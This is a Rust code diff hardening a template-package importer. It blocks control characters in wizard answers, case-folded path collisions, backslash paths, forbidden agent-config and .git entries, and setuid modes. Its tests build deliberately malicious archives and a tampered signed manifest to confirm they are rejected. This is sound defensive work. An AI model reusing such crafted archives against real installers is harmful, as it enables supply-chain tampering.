     // Identify managed paths removed in the new template version (excluding active rename sources).
+    // IMP-05: never treat unsafe lock entries as deletion candidates — drop them from the lock only.
     let mut removed_candidates: Vec<String> = Vec::new();
     for old_path in lock.managed_files.keys() {
+        if !is_safe_template_manageable_path(old_path) {
+            continue;
+        }
         if !requested_managed.contains(old_path) && !rename_from_set.contains(old_path) {
             resolve_sandbox_path_no_symlink(&canonical_root, old_path)?;
             removed_candidates.push(old_path.clone());
@@ -2089,12 +2343,20 @@ pub fn upgrade_template_with_options(
         )));
     }
 
-    // Always capture an automatic shadow snapshot first so user customizations remain recoverable.
-    let safety_cp = checkpoint::create_checkpoint(
+    // PERF-06: prefer incremental checkpoint over managed_paths; fall back to full on failure.
+    let mut safety_paths: Vec<String> = lock_managed.iter().cloned().collect();
+    for p in &requested_managed {
+        if is_safe_template_manageable_path(p) && !safety_paths.iter().any(|x| x == p) {
+            safety_paths.push(p.clone());
+        }
+    }
+    let safety_cp = checkpoint::create_upgrade_safety_checkpoint(
         &canonical_root,
         &format!("Auto checkpoint before template upgrade to {to_version}"),
+        &safety_paths,
     )?;
 
+    let upgrade_outcome = (|| -> Result<TemplateUpgradeReport, PmError> {
     let mut updated_files = Vec::new();
     let mut conflict_warnings = Vec::new();
     let mut conflicted_files: Vec<TemplateConflictItem> = Vec::new();
@@ -2106,6 +2368,14 @@ pub fn upgrade_template_with_options(
     for path in &unauthorized_overreach {
         conflict_warnings.push(format!(
             "已拦截升级包越权声明的受控路径 `{path}`，已保留用户业务文件不变；如需回滚可执行 wpmmcc-dev checkpoint restore --id {}",
+            safety_cp.checkpoint_id
+        ));
+    }
+
+    for path in &unsafe_lock_managed {
+        lock.managed_files.remove(path);
+        conflict_warnings.push(format!(
+            "已从托管集合移除越权路径 `{path}`（历史锁残留），保留磁盘文件且后续升级不再覆盖；如需回滚可执行 wpmmcc-dev checkpoint restore --id {}",
             safety_cp.checkpoint_id
         ));
     }
@@ -2160,11 +2430,12 @@ pub fn upgrade_template_with_options(
             let existing_mode = resolve_sandbox_path_no_symlink(&canonical_root, rel_posix)
                 .ok()
                 .and_then(|p| read_file_mode(&p));
+            let mode = existing_mode.or_else(|| parsed.scaffold_modes.get(rel_posix).copied());
             atomic_write_bytes_in_sandbox_with_mode(
                 &canonical_root,
                 rel_posix,
                 rendered,
-                existing_mode,
+                mode,
             )?;
             let _ = remove_file_in_sandbox(&canonical_root, &new_rel);
             lock.managed_files
@@ -2319,7 +2590,7 @@ pub fn upgrade_template_with_options(
         template_id: lock.template_id,
         from_version,
         to_version,
-        safety_checkpoint_id: safety_cp.checkpoint_id,
+        safety_checkpoint_id: safety_cp.checkpoint_id.clone(),
         updated_files,
         preserved_user_files,
         conflict_warnings,
@@ -2331,6 +2602,17 @@ pub fn upgrade_template_with_options(
         pending_renames,
         renamed_files,
     })
+    })();
+
+    match upgrade_outcome {
+        Ok(report) => Ok(report),
+        Err(e) => Err(recover_after_template_mutation_failure(
+            &canonical_root,
+            &safety_cp.checkpoint_id,
+            e,
+            "模板升级",
+        )),
+    }
 }
 
 fn json_scalar_to_string(val: &serde_json::Value) -> Option<String> {
@@ -2793,12 +3075,29 @@ fn is_wizard_field_visible(
     .is_some_and(|v| v == cond.equals)
 }
 
+/// IMP-11: reject newlines / ASCII control characters in project names and wizard answers
+/// so placeholder expansion cannot inject multi-line YAML/shell payloads.
+fn reject_answer_control_chars(label: &str, value: &str) -> Result<(), PmError> {
+    if value.chars().any(|c| c == '\n' || c == '\r' || (c.is_control() && c != '\t')) {
+        return Err(PmError::InvalidParam(format!(
+            "模板向导参数 `{label}` 不能包含换行或控制字符"
+        )));
+    }
+    Ok(())
+}
+
 fn resolve_and_validate_wizard_answers(
     wizard_fields: &[TemplateWizardField],
     provided: &BTreeMap<String, String>,
     project_name: &str,
     project_slug: &str,
 ) -> Result<BTreeMap<String, String>, PmError> {
+    reject_answer_control_chars("project_name", project_name)?;
+    reject_answer_control_chars("project_slug", project_slug)?;
+    for (k, v) in provided {
+        reject_answer_control_chars(k, v)?;
+    }
+
     let mut resolved = provided.clone();
     resolved.insert("project_name".to_string(), project_name.to_string());
     resolved.insert("project_slug".to_string(), project_slug.to_string());
@@ -3106,6 +3405,18 @@ fn build_concise_unified_diff(rel_posix: &str, local_bytes: &[u8], new_bytes: &[
 struct ParsedTemplateArchive {
     report: TemplatePreviewReport,
     scaffold_files: Vec<(String, Vec<u8>)>,
+    /// COMP-02: sanitized POSIX modes (only 0o644 or 0o755) keyed by scaffold rel path.
+    scaffold_modes: BTreeMap<String, u32>,
+}
+
+/// COMP-02: collapse archive/source modes to 0644 or 0755; clear setuid/setgid/sticky.
+fn sanitize_tplpkg_mode(raw_mode: u32) -> u32 {
+    let bits = raw_mode & 0o777;
+    if bits & 0o111 != 0 {
+        0o755
+    } else {
+        0o644
+    }
 }
 
 fn inspect_archive_file(tplpkg_path: &Path) -> Result<ParsedTemplateArchive, PmError> {
@@ -3176,10 +3487,12 @@ fn inspect_archive_reader_with_bounds<R: Read>(
     let mut manifest_opt: Option<TemplateManifest> = None;
     let mut wizard_schema_bytes: Option<Vec<u8>> = None;
     let mut scaffold_files: Vec<(String, Vec<u8>)> = Vec::new();
+    let mut scaffold_modes: BTreeMap<String, u32> = BTreeMap::new();
     let mut safety_warnings: Vec<String> = Vec::new();
     let mut security_fatal = false;
     let mut entry_count = 0usize;
     let mut total_uncompressed_bytes = 0u64;
+    let mut seen_collision_keys: BTreeSet<String> = BTreeSet::new();
 
     for entry_res in archive
         .entries()
@@ -3200,23 +3513,39 @@ fn inspect_archive_reader_with_bounds<R: Read>(
             safety_warnings.push("包含禁止的符号链接/硬链接条目".to_string());
             continue;
         }
-        let Ok(raw_path) = entry.path() else {
-            security_fatal = true;
-            safety_warnings.push("存在无法解析路径的归档条目".to_string());
-            continue;
-        };
-        let norm = match normalize_safe_rel_path(&raw_path) {
-            Ok(p) => p,
+        // Prefer raw archive path bytes (not host Path) so literal `\` is rejected like cloud scan.
+        let raw_path = String::from_utf8_lossy(&entry.path_bytes()).into_owned();
+        let norm = match wpmmcc_protocol::archive_path::normalize(&raw_path) {
+            Ok(n) => n.posix,
             Err(err) => {
                 security_fatal = true;
-                safety_warnings.push(err.to_string());
+                safety_warnings.push(format!("{err}: {raw_path}"));
                 continue;
             }
         };
+        // H04: collision_key duplicates are security_fatal (scan must equal install),
+        // including directory entries (file↔dir / dir↔dir collisions).
+        let ckey = wpmmcc_protocol::archive_path::collision_key(
+            &wpmmcc_protocol::archive_path::NormPath {
+                posix: norm.clone(),
+            },
+        );
+        if !seen_collision_keys.insert(ckey) {
+            security_fatal = true;
+            safety_warnings.push(format!("模板包不允许重复归档路径（碰撞）: {norm}"));
+            continue;
+        }
+        // H04: excluded names (incl. case variants like `.GIT` / `scaffold/.mcp.json`) reject the whole package.
+        if crate::is_workspace_excluded(&norm) {
+            security_fatal = true;
+            safety_warnings.push(format!("模板包包含禁止路径: {norm}"));
+            continue;
+        }
         if kind.is_dir() {
             continue;
         }
 
+        let declared_mode = sanitize_tplpkg_mode(entry.header().mode().unwrap_or(0o644));
         let declared_size = entry.header().size().unwrap_or(0);
         if declared_size > bounds.max_entry_bytes {
             return Err(PmError::ArchiveError(format!(
@@ -3273,15 +3602,15 @@ fn inspect_archive_reader_with_bounds<R: Read>(
                     "包含脚本或可执行文件 `{rel}`（wpmmcc-dev 导入时绝不自动执行）"
                 ));
             }
+            scaffold_modes.insert(rel.to_string(), declared_mode);
             scaffold_files.push((rel.to_string(), buf));
         }
     }
 
     let manifest = manifest_opt
         .ok_or_else(|| PmError::ArchiveError("模板包缺少必需的 template.json 元数据".to_string()))?;
+    ensure_template_schema_version_1x(&manifest.schema_version, "template.json")?;
 
-    let actual_content_blake3 =
-        compute_template_content_blake3(&manifest, wizard_schema_bytes.as_deref(), &scaffold_files);
     let has_sig_metadata = manifest.content_blake3.is_some()
         || manifest.signature_b64.is_some()
         || manifest.signer_public_key_b64.is_some();
@@ -3295,15 +3624,23 @@ fn inspect_archive_reader_with_bounds<R: Read>(
             manifest.signer_public_key_b64.as_deref(),
             manifest.signature_b64.as_deref(),
         ) {
-            (Some(expected_b3), Some(pub_b64), Some(sig_b64))
-                if expected_b3.eq_ignore_ascii_case(&actual_content_blake3) =>
-            {
-                let msg = canonical_tplpkg_signing_message(
-                    &manifest.template_id,
-                    &manifest.version,
-                    &actual_content_blake3,
-                );
-                verify_ed25519_b64(pub_b64, msg.as_bytes(), sig_b64)
+            (Some(expected_b3), Some(pub_b64), Some(sig_b64)) => {
+                match template_content_blake3_matches(
+                    expected_b3,
+                    &manifest,
+                    wizard_schema_bytes.as_deref(),
+                    &scaffold_files,
+                ) {
+                    Some(matched_b3) => {
+                        let msg = canonical_tplpkg_signing_message(
+                            &manifest.template_id,
+                            &manifest.version,
+                            &matched_b3,
+                        );
+                        verify_ed25519_b64(pub_b64, msg.as_bytes(), sig_b64)
+                    }
+                    None => false,
+                }
             }
             _ => false,
         };
@@ -3362,6 +3699,21 @@ fn inspect_archive_reader_with_bounds<R: Read>(
         }
     }
 
+    // IMP-05: warn (non-fatal) when managed_paths overreach into business code.
+    let safe_managed_paths: Vec<String> = manifest
+        .managed_paths
+        .iter()
+        .filter(|p| is_safe_template_manageable_path(p))
+        .cloned()
+        .collect();
+    for raw in &manifest.managed_paths {
+        if !is_safe_template_manageable_path(raw) {
+            safety_warnings.push(format!(
+                "模板 managed_paths 声明了非托管白名单路径 `{raw}`：预览/导入将忽略托管，文件仍可安装但不进入升级覆盖集"
+            ));
+        }
+    }
+
     let official_pub = std::env::var("WPMMCC_TEMPLATE_REGISTRY_PUBKEY").ok();
     let signature_trust_level = classify_signature_trust_level(
         has_sig_metadata,
@@ -3373,8 +3725,24 @@ fn inspect_archive_reader_with_bounds<R: Read>(
     let files: Vec<String> = scaffold_files.iter().map(|(p, _)| p.clone()).collect();
     let file_count = files.len().min(u32::MAX as usize) as u32;
 
+    // IMP-06-NARROW: preview group for Agent/IDE behavior files (full text) + instruction warnings.
+    let agent_ide_behavior_files =
+        crate::agent_ide_behavior::collect_agent_ide_behavior_files(&scaffold_files);
+    crate::agent_ide_behavior::push_instruction_file_warnings(
+        &scaffold_files,
+        &mut safety_warnings,
+    );
+    for f in &agent_ide_behavior_files {
+        if f.will_quarantine {
+            safety_warnings.push(format!(
+                "自动运行/钩子文件 `{}` 在未受信导入时将写入 `.wpmmcc-dev/quarantine/`，受信后可由人类放行",
+                f.path
+            ));
+        }
+    }
+
     let report = TemplatePreviewReport {
-        managed_paths: manifest.managed_paths.clone(),
+        managed_paths: safe_managed_paths,
         manifest,
         file_count,
         files,
@@ -3385,11 +3753,13 @@ fn inspect_archive_reader_with_bounds<R: Read>(
         signature_trust_level,
         wizard_fields,
         recipe_valid,
+        agent_ide_behavior_files,
     };
 
     Ok(ParsedTemplateArchive {
         report,
         scaffold_files,
+        scaffold_modes,
     })
 }
 
@@ -3422,7 +3792,78 @@ fn hash_len_prefixed(hasher: &mut blake3::Hasher, data: &[u8]) {
     hasher.update(data);
 }
 
+fn hash_optional_str(hasher: &mut blake3::Hasher, value: Option<&str>) {
+    match value {
+        Some(s) => {
+            hasher.update(&[1u8]);
+            hash_len_prefixed(hasher, s.as_bytes());
+        }
+        None => {
+            hasher.update(&[0u8]);
+        }
+    }
+}
+
+/// Content-hash fields covered by `wpmmcc-tplpkg-content-v2`:
+/// `schema_version`, `template_id`, `name`, `version`, `profile`, `description`, `author`,
+/// `primary_category`, `category`, `created_at`, `managed_paths`, wizard schema bytes,
+/// scaffold file paths/bytes, and `migrations.renames` (when present).
+/// Signature metadata (`content_blake3` / `signer_*` / `signature_*`) is intentionally excluded.
 fn compute_template_content_blake3(
+    manifest: &TemplateManifest,
+    wizard_schema_bytes: Option<&[u8]>,
+    scaffold_files: &[(String, Vec<u8>)],
+) -> String {
+    let mut hasher = blake3::Hasher::new();
+    hasher.update(b"wpmmcc-tplpkg-content-v2\n");
+    hash_len_prefixed(&mut hasher, manifest.schema_version.as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.template_id.as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.name.as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.version.as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.profile.as_str().as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.description.as_bytes());
+    hash_len_prefixed(&mut hasher, manifest.author.as_bytes());
+    hash_optional_str(&mut hasher, manifest.primary_category.as_deref());
+    hash_optional_str(&mut hasher, manifest.category.as_deref());
+    hash_len_prefixed(&mut hasher, manifest.created_at.as_bytes());
+    hasher.update(&(manifest.managed_paths.len() as u64).to_le_bytes());
+    for mp in &manifest.managed_paths {
+        hash_len_prefixed(&mut hasher, mp.as_bytes());
+    }
+    match wizard_schema_bytes {
+        Some(wb) => {
+            hasher.update(&[1u8]);
+            hash_len_prefixed(&mut hasher, wb);
+        }
+        None => {
+            hasher.update(&[0u8]);
+        }
+    }
+    let mut sorted: Vec<(&str, &[u8])> = scaffold_files
+        .iter()
+        .map(|(p, b)| (p.as_str(), b.as_slice()))
+        .collect();
+    sorted.sort_by(|a, b| a.0.cmp(b.0));
+    hasher.update(&(sorted.len() as u64).to_le_bytes());
+    for (rel_posix, bytes) in sorted {
+        hash_len_prefixed(&mut hasher, rel_posix.as_bytes());
+        hash_len_prefixed(&mut hasher, bytes);
+    }
+    if let Some(ref mig) = manifest.migrations
+        && !mig.renames.is_empty()
+    {
+        hasher.update(b"migrations-renames-v1\n");
+        hasher.update(&(mig.renames.len() as u64).to_le_bytes());
+        for r in &mig.renames {
+            hash_len_prefixed(&mut hasher, r.from.as_bytes());
+            hash_len_prefixed(&mut hasher, r.to.as_bytes());
+        }
+    }
+    hasher.finalize().to_hex().to_string()
+}
+
+// compat: since 2026-05, remove once market packs are re-signed under content-v2
+fn compute_template_content_blake3_v1_compat(
     manifest: &TemplateManifest,
     wizard_schema_bytes: Option<&[u8]>,
     scaffold_files: &[(String, Vec<u8>)],
@@ -3469,6 +3910,27 @@ fn compute_template_content_blake3(
     hasher.finalize().to_hex().to_string()
 }
 
+fn template_content_blake3_matches(
+    expected_b3: &str,
+    manifest: &TemplateManifest,
+    wizard_schema_bytes: Option<&[u8]>,
+    scaffold_files: &[(String, Vec<u8>)],
+) -> Option<String> {
+    let actual_v2 =
+        compute_template_content_blake3(manifest, wizard_schema_bytes, scaffold_files);
+    if expected_b3.eq_ignore_ascii_case(&actual_v2) {
+        return Some(actual_v2);
+    }
+    // compat: accept legacy content-v1 digests so already-published packs still verify
+    let actual_v1 =
+        compute_template_content_blake3_v1_compat(manifest, wizard_schema_bytes, scaffold_files);
+    if expected_b3.eq_ignore_ascii_case(&actual_v1) {
+        Some(actual_v1)
+    } else {
+        None
+    }
+}
+
 fn canonical_tplpkg_signing_message(
     template_id: &str,
     version: &str,
@@ -3493,10 +3955,11 @@ fn append_in_memory_file<W: std::io::Write>(
     builder: &mut tar::Builder<W>,
     path: &str,
     data: &[u8],
+    mode: u32,
 ) -> Result<(), PmError> {
     let mut header = tar::Header::new_gnu();
     header.set_size(data.len() as u64);
-    header.set_mode(0o644);
+    header.set_mode(sanitize_tplpkg_mode(mode));
     header.set_cksum();
     builder
         .append_data(&mut header, path, data)
@@ -3528,7 +3991,8 @@ fn collect_template_source_files(canonical_root: &Path) -> Result<Vec<(String, P
             .path()
             .strip_prefix(canonical_root)
             .map_err(|e| PmError::ArchiveError(e.to_string()))?;
-        let rel_posix = normalize_safe_rel_path(rel)?;
+        // Workspace traversal uses loose normalize; archive-strict rules apply on `.tplpkg` scan/import.
+        let rel_posix = normalize_workspace_rel_path(rel)?;
         if rel_posix == TEMPLATE_LOCK_FILE || is_workspace_excluded(&rel_posix) {
             continue;
         }
@@ -4051,6 +4515,8 @@ fn render_template_file_bytes(
     ))
 }
 
+/// IMP-11: single-pass placeholder expansion. Values are never re-scanned, so an
+/// answer containing `{{other}}` cannot recursively expand other placeholders.
 fn render_placeholders_with_answers(
     raw: &[u8],
     project_name: &str,
@@ -4059,11 +4525,11 @@ fn render_placeholders_with_answers(
 ) -> Vec<u8> {
     match std::str::from_utf8(raw) {
         Ok(text) => {
-            let mut rendered = text
-                .replace("{{project_name}}", project_name)
-                .replace("{{PROJECT_NAME}}", project_name)
-                .replace("{{project_slug}}", project_slug)
-                .replace("{{PROJECT_SLUG}}", project_slug);
+            let mut repls: BTreeMap<&str, &str> = BTreeMap::new();
+            repls.insert("project_name", project_name);
+            repls.insert("PROJECT_NAME", project_name);
+            repls.insert("project_slug", project_slug);
+            repls.insert("PROJECT_SLUG", project_slug);
             for (k, v) in answers {
                 if matches!(
                     k.as_str(),
@@ -4071,9 +4537,32 @@ fn render_placeholders_with_answers(
                 ) {
                     continue;
                 }
-                rendered = rendered.replace(&format!("{{{{{k}}}}}"), v);
+                repls.insert(k.as_str(), v.as_str());
             }
-            rendered.into_bytes()
+
+            let mut out = String::with_capacity(text.len());
+            let mut rest = text;
+            while let Some(start) = rest.find("{{") {
+                out.push_str(&rest[..start]);
+                let after_open = &rest[start + 2..];
+                match after_open.find("}}") {
+                    Some(end) => {
+                        let key = &after_open[..end];
+                        if let Some(val) = repls.get(key) {
+                            out.push_str(val);
+                        } else {
+                            out.push_str(&rest[start..start + 2 + end + 2]);
+                        }
+                        rest = &after_open[end + 2..];
+                    }
+                    None => {
+                        out.push_str(&rest[start..]);
+                        rest = "";
+                    }
+                }
+            }
+            out.push_str(rest);
+            out.into_bytes()
         }
         Err(_) => raw.to_vec(),
     }
@@ -4116,6 +4605,159 @@ mod tests {
         )
         .unwrap();
         atomic_write_bytes(&root.join("src/index.ts"), b"export const v = 1;\n").unwrap();
+    }
+
+    fn build_test_tplpkg(entries: &[(&str, &[u8])]) -> Vec<u8> {
+        let mut tar_buf = Vec::new();
+        {
+            let mut builder = tar::Builder::new(&mut tar_buf);
+            for (path, data) in entries {
+                append_in_memory_file(&mut builder, path, data, 0o644).unwrap();
+            }
+            builder.finish().unwrap();
+        }
+        zstd::stream::encode_all(std::io::Cursor::new(&tar_buf), 3).unwrap()
+    }
+
+    fn build_test_tplpkg_typed(
+        entries: &[(&str, tar::EntryType, &[u8])],
+    ) -> Vec<u8> {
+        let mut tar_buf = Vec::new();
+        {
+            let mut builder = tar::Builder::new(&mut tar_buf);
+            for (path, etype, data) in entries {
+                let mut header = tar::Header::new_gnu();
+                header.set_entry_type(*etype);
+                header.set_size(if matches!(etype, tar::EntryType::Regular) {
+                    data.len() as u64
+                } else {
+                    0
+                });
+                header.set_mode(0o644);
+                // Craft paths (incl. `\`) that `set_path` may reject; checksum after name write.
+                header.set_path(path).unwrap_or_else(|_| {
+                    let bytes = path.as_bytes();
+                    let mut name_field = [0u8; 100];
+                    let n = bytes.len().min(100);
+                    name_field[..n].copy_from_slice(&bytes[..n]);
+                    header.as_gnu_mut().unwrap().name = name_field;
+                });
+                header.set_cksum();
+                builder.append(&header, *data).unwrap();
+            }
+            builder.finish().unwrap();
+        }
+        zstd::stream::encode_all(std::io::Cursor::new(&tar_buf), 3).unwrap()
+    }
+
+    #[test]
+    fn h04_pub01_archive_collisions_exclusions_and_backslash() {
+        let manifest_owned = serde_json::to_vec(&TemplateManifest {
+            schema_version: "1.0".into(),
+            template_id: "t-h04".into(),
+            name: "H04".into(),
+            version: "1.0.0".into(),
+            profile: ProjectProfile::Web,
+            primary_category: None,
+            category: None,
+            description: "h04".into(),
+            author: "tester".into(),
+            managed_paths: vec!["AGENTS.md".into()],
+            created_at: Utc::now().to_rfc3339(),
+            content_blake3: None,
+            signer_public_key_b64: None,
+            signature_b64: None,
+            migrations: None,
+        })
+        .unwrap();
+        let manifest = manifest_owned.as_slice();
+
+        // Duplicate collision_key (case fold) → security_fatal.
+        let dup = build_test_tplpkg(&[
+            ("template.json", manifest),
+            ("scaffold/AGENTS.md", b"# a\n"),
+            ("scaffold/agents.md", b"# b\n"),
+        ]);
+        let dup_prev = inspect_archive_bytes_with_bounds(&dup, TemplateArchiveBounds::default())
+            .unwrap()
+            .report;
+        assert!(
+            !dup_prev.safe_to_import,
+            "case-folded duplicate must be fatal: {:?}",
+            dup_prev.safety_warnings
+        );
+        assert!(
+            dup_prev
+                .safety_warnings
+                .iter()
+                .any(|w| w.contains("重复") || w.contains("碰撞")),
+            "warnings={:?}",
+            dup_prev.safety_warnings
+        );
+
+        // File ↔ directory collision on same collision_key (ASCII fold).
+        let dir_collide = build_test_tplpkg_typed(&[
+            ("template.json", tar::EntryType::Regular, manifest),
+            ("scaffold/agents.md", tar::EntryType::Directory, b""),
+            ("scaffold/AGENTS.md", tar::EntryType::Regular, b"# agents\n"),
+        ]);
+        let dir_prev =
+            inspect_archive_bytes_with_bounds(&dir_collide, TemplateArchiveBounds::default())
+                .unwrap()
+                .report;
+        assert!(!dir_prev.safe_to_import);
+
+        // Backslash in archive path → fatal (no silent convert).
+        let slash = build_test_tplpkg_typed(&[
+            ("template.json", tar::EntryType::Regular, manifest),
+            ("scaffold/a\\b.txt", tar::EntryType::Regular, b"x"),
+        ]);
+        let slash_prev =
+            inspect_archive_bytes_with_bounds(&slash, TemplateArchiveBounds::default())
+                .unwrap()
+                .report;
+        assert!(!slash_prev.safe_to_import);
+        assert!(
+            slash_prev
+                .safety_warnings
+                .iter()
+                .any(|w| w.contains("反斜杠")),
+            "warnings={:?}",
+            slash_prev.safety_warnings
+        );
+
+        // scaffold/.mcp.json must fail preview (not silent import skip).
+        let mcp = build_test_tplpkg(&[
+            ("template.json", manifest),
+            ("scaffold/AGENTS.md", b"# ok\n"),
+            ("scaffold/.mcp.json", br#"{"mcpServers":{}}"#),
+        ]);
+        let mcp_prev = inspect_archive_bytes_with_bounds(&mcp, TemplateArchiveBounds::default())
+            .unwrap()
+            .report;
+        assert!(
+            !mcp_prev.safe_to_import,
+            "scaffold/.mcp.json must be security_fatal at preview"
+        );
+        assert!(
+            mcp_prev
+                .safety_warnings
+                .iter()
+                .any(|w| w.contains("禁止路径")),
+            "warnings={:?}",
+            mcp_prev.safety_warnings
+        );
+
+        // Case-folded agent config + .GIT under scaffold.
+        let git = build_test_tplpkg(&[
+            ("template.json", manifest),
+            ("scaffold/AGENTS.md", b"# ok\n"),
+            ("scaffold/.GIT/config", b"[core]\n"),
+        ]);
+        let git_prev = inspect_archive_bytes_with_bounds(&git, TemplateArchiveBounds::default())
+            .unwrap()
+            .report;
+        assert!(!git_prev.safe_to_import);
     }
 
     #[test]
@@ -4173,11 +4815,25 @@ mod tests {
         assert_eq!(lb_rep.bundle.level, TemplateValidationLevel::Instantiate);
         assert_eq!(lb_rep.bundle.package_sha256, static_rep.bundle.package_sha256);
 
-        // Without WPMMCC_VALIDATE_LC_SMOKE=1 / CI=true, L-C stays Fail-Closed.
+        // Without WPMMCC_VALIDATE_LC_SMOKE=1, L-C stays Fail-Closed (CI=true alone is not enough).
         let lc_rep =
             validate_template(&pkg, TemplateValidationLevel::EnvLive, &BTreeMap::new()).unwrap();
         assert!(!lc_rep.passed, "L-C without smoke opt-in must Fail-Closed");
         assert!(!lc_rep.errors.is_empty());
+    }
+
+    #[test]
+    fn agt01_ci_true_alone_does_not_enable_lc_smoke() {
+        // Pure-function check: CI env is intentionally ignored by lc_smoke_enabled_from_env.
+        assert!(
+            !lc_smoke_enabled_from_env(None),
+            "missing WPMMCC_VALIDATE_LC_SMOKE must not enable smoke (even if CI=true in process)"
+        );
+        assert!(!lc_smoke_enabled_from_env(Some("0")));
+        assert!(!lc_smoke_enabled_from_env(Some("false")));
+        assert!(lc_smoke_enabled_from_env(Some("1")));
+        assert!(lc_smoke_enabled_from_env(Some("true")));
+        assert!(lc_smoke_enabled_from_env(Some("YES")));
     }
 
     #[test]
@@ -4234,7 +4890,7 @@ provider = "ollama"
         let encoder = zstd::stream::Encoder::new(out_file, 3).unwrap();
         let mut builder = tar::Builder::new(encoder);
         for (path, data) in entries {
-            append_in_memory_file(&mut builder, &path, &data).unwrap();
+            append_in_memory_file(&mut builder, &path, &data, 0o644).unwrap();
         }
         builder.into_inner().unwrap().finish().unwrap();
     }
@@ -4360,6 +5016,80 @@ provider = "ollama"
     }
 
     #[test]
+    fn imp08_description_only_change_fails_signature_verify() {
+        let g = Guard::new("imp08-desc");
+        let src_dir = g.0.join("src");
+        fs::create_dir_all(&src_dir).unwrap();
+        seed_minimal_workspace(&src_dir);
+
+        let rng = SystemRandom::new();
+        let pkcs8 = Ed25519KeyPair::generate_pkcs8(&rng).unwrap();
+        let signed_pkg = g.0.join("signed.tplpkg");
+        pack_template_signed(
+            &src_dir,
+            &signed_pkg,
+            "imp08-tpl",
+            "IMP08",
+            "1.0.0",
+            "original description",
+            Some(pkcs8.as_ref()),
+        )
+        .unwrap();
+        assert!(preview_template(&signed_pkg).unwrap().signature_verified);
+
+        let mutated = g.0.join("desc-mutated.tplpkg");
+        repack_tplpkg_with_mutation(&signed_pkg, &mutated, |path, buf| {
+            if path == "template.json" {
+                let mut m: TemplateManifest = serde_json::from_slice(buf).unwrap();
+                m.description = "tampered description only".to_string();
+                *buf = serde_json::to_vec_pretty(&m).unwrap();
+            }
+        });
+        let prev = preview_template(&mutated).unwrap();
+        assert!(!prev.signature_verified);
+        assert!(!prev.safe_to_import);
+        assert_eq!(prev.signature_trust_level, "tampered");
+        assert!(
+            prev.safety_warnings
+                .iter()
+                .any(|w| w.contains(TPLPKG_SIG_VERIFY_FAILED_WARNING))
+        );
+    }
+
+    #[test]
+    fn comp01_lock_and_manifest_reject_future_schema_version() {
+        assert!(ensure_template_schema_version_1x("1.0", "lock").is_ok());
+        assert!(ensure_template_schema_version_1x("1.99", "lock").is_ok());
+        let err = ensure_template_schema_version_1x("2.0", ".template-lock.json").unwrap_err();
+        assert!(matches!(err, PmError::InvalidParam(_)));
+        assert!(err.to_string().contains("1.x"));
+
+        let g = Guard::new("comp01-sv");
+        let src_dir = g.0.join("src");
+        fs::create_dir_all(&src_dir).unwrap();
+        seed_minimal_workspace(&src_dir);
+        let pkg = g.0.join("future-sv.tplpkg");
+        pack_template(&src_dir, &pkg, "comp01-tpl", "COMP01", "1.0.0", "sv").unwrap();
+        let future = g.0.join("future.tplpkg");
+        repack_tplpkg_with_mutation(&pkg, &future, |path, buf| {
+            if path == "template.json" {
+                let mut m: TemplateManifest = serde_json::from_slice(buf).unwrap();
+                m.schema_version = "99.0".to_string();
+                // Drop signature metadata so hash/signature path does not mask schema check.
+                m.content_blake3 = None;
+                m.signer_public_key_b64 = None;
+                m.signature_b64 = None;
+                *buf = serde_json::to_vec_pretty(&m).unwrap();
+            }
+        });
+        let err = preview_template(&future).unwrap_err();
+        assert!(
+            matches!(err, PmError::InvalidParam(ref m) if m.contains("schema_version")),
+            "got {err}"
+        );
+    }
+
+    #[test]
     fn r07_overwrite_commit_failure_messages_distinguish_rollback_vs_not_rolled_back() {
         let rolled = format_overwrite_commit_failure(
             "CP-safe-1",
@@ -4430,6 +5160,148 @@ provider = "ollama"
                 && stuck_msg.contains("injected restore failure")
                 && !stuck_msg.contains("已回滚至安全快照"),
             "{stuck_msg}"
+        );
+        assert!(
+            matches!(stuck, PmError::RecoveryRequired(_)),
+            "STAB-01: restore failure must be RecoveryRequired, got {stuck:?}"
+        );
+        assert!(
+            checkpoint::is_workspace_needs_recovery(&dest).is_some(),
+            "STAB-01: restore failure must mark needs_recovery"
+        );
+    }
+
+    #[test]
+    fn stab03_corrupt_wpmmcc_json_overwrite_fail_closed_unless_explicit_mint_flag() {
+        let g = Guard::new("stab03-corrupt-id");
+        let src_dir = g.0.join("src");
+        fs::create_dir_all(&src_dir).unwrap();
+        seed_minimal_workspace(&src_dir);
+        let pkg = g.0.join("stab03.tplpkg");
+        pack_template(&src_dir, &pkg, "stab03-tpl", "STAB03", "1.0.0", "s3").unwrap();
+
+        let dest = g.0.join("app");
+        import_template(&pkg, &dest, "STAB03 App").unwrap();
+        let before: WpmmccProject =
+            serde_json::from_str(&fs::read_to_string(dest.join("wpmmcc.json")).unwrap()).unwrap();
+        fs::write(dest.join("wpmmcc.json"), "{not-json").unwrap();
+
+        let err = import_template_with_wizard(
+            &pkg,
+            &dest,
+            "Overwrite",
+            &[],
+            &TemplateImportOptions {
+                overwrite: true,
+                require_signature: false,
+                ..Default::default()
+            },
+        )
+        .expect_err("corrupt identity must fail closed");
+        assert!(
+            matches!(err, PmError::InvalidParam(ref m) if m.contains("损坏的 wpmmcc.json") && m.contains("拒绝静默重建身份")),
+            "got {err}"
+        );
+        assert_eq!(
+            fs::read_to_string(dest.join("wpmmcc.json")).unwrap(),
+            "{not-json",
+            "fail-closed must not rewrite corrupt identity"
+        );
+
+        let allowed = import_template_with_wizard(
+            &pkg,
+            &dest,
+            "Overwrite Mint",
+            &[],
+            &TemplateImportOptions {
+                overwrite: true,
+                require_signature: false,
+                allow_mint_new_identity_on_corrupt: true,
+                ..Default::default()
+            },
+        )
+        .expect("explicit mint flag must allow overwrite");
+        assert_ne!(
+            allowed.project.project_id, before.project_id,
+            "explicit mint creates a new identity"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn stab01_upgrade_mid_failure_marks_needs_recovery_when_restore_fails() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let g = Guard::new("stab01-upgrade");
+        let src_v1 = g.0.join("src-v1");
+        fs::create_dir_all(&src_v1).unwrap();
+        seed_minimal_workspace(&src_v1);
+        let pkg_v1 = g.0.join("v1.tplpkg");
+        pack_template(&src_v1, &pkg_v1, "stab01-tpl", "STAB01", "1.0.0", "v1").unwrap();
+
+        let dest = g.0.join("app");
+        import_template(&pkg_v1, &dest, "STAB01 App").unwrap();
+
+        let src_v2 = g.0.join("src-v2");
